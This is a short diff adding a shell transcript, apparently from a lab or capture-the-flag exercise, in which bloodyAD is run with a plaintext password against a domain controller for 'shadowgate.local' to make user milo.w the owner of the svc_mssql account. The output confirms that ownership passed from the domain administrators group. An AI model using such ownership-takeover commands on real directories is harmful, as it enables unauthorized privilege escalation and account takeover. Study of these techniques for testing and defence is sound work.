@@ -1,0 +1,3 @@
+$ bloodyad --host 10.0.27.87 -d shadowgate.local -u milo.w -p Shadowgate2!2026 set owner svc_mssql milo.w
+
+[+] Old owner S-1-5-21-2396436576-3267128377-3646372360-512 is now replaced by milo.w on svc_mssql
